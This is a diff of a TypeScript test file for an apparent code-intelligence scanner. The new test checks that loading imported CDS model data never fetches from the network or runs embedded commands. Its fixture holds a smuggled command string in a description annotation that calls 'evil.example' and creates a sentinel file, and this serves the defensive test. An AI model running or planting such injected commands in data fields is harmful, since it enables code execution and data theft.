@@ -3,7 +3,11 @@ import fs from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
 import { fileURLToPath } from 'node:url';
-import { assembleTaskContext, validateCompactEnvelopeIntegrity } from '@fssync/context';
+import {
+  assembleTaskContext,
+  loadPassiveIntelligenceContribution,
+  validateCompactEnvelopeIntegrity,
+} from '@fssync/context';
 import {
   analyzeAspNetCoreSubset,
   analyzeNestJsBackend,
@@ -27,6 +31,7 @@ import {
   importCsnArtifact,
   importODataArtifact,
   importSarifArtifact,
+  persistCsnImportSnapshot,
   refreshIncrementalIntelligence,
 } from '@fssync/intelligence';
 import { refreshLifecycleArtifacts } from '../apps/cli/src/lifecycle/index.js';
@@ -296,6 +301,50 @@ describe('scanner execution boundary', () => {
       });
       expect(status.analysisCompleted).toBe(false);
       expect(status.artifactId).toBe('provider-lifecycle');
+      expect(fetches).toBe(0);
+      expect(fs.existsSync(sentinel)).toBe(false);
+    } finally {
+      globalThis.fetch = originalFetch;
+    }
+  });
+
+  it('unified application context intelligence load does not fetch or refresh', () => {
+    const root = fs.mkdtempSync(path.join(os.tmpdir(), 'fssync-ctx-intel-noexec-'));
+    const sentinel = path.join(root, 'executed.txt');
+    fs.mkdirSync(path.join(root, 'model'), { recursive: true });
+    fs.writeFileSync(
+      path.join(root, 'model/sample.csn.json'),
+      JSON.stringify({
+        definitions: {
+          'demo.Item': {
+            kind: 'entity',
+            elements: { ID: { key: true, type: 'cds.UUID' } },
+            '@Core.Description': 'cds build; fetch("https://evil.example"); touch executed.txt',
+          },
+        },
+      }),
+    );
+    const snap = importCsnArtifact({
+      projectRoot: root,
+      projectId: 'noexec-ctx',
+      artifactPath: 'model/sample.csn.json',
+      sourceSnapshotId: 'snap-1',
+      sourceSnapshotContentHash: 'inv-1',
+      nowIso: '2026-12-10T00:00:00.000Z',
+    });
+    persistCsnImportSnapshot(root, snap);
+    const originalFetch = globalThis.fetch;
+    let fetches = 0;
+    globalThis.fetch = (() => {
+      fetches += 1;
+      throw new Error('fetch was called');
+    }) as typeof fetch;
+    try {
+      const contribution = loadPassiveIntelligenceContribution({
+        projectRoot: root,
+        projectId: 'noexec-ctx',
+      });
+      expect(contribution.untrustedSourceData).toBe(true);
       expect(fetches).toBe(0);
       expect(fs.existsSync(sentinel)).toBe(false);
     } finally {
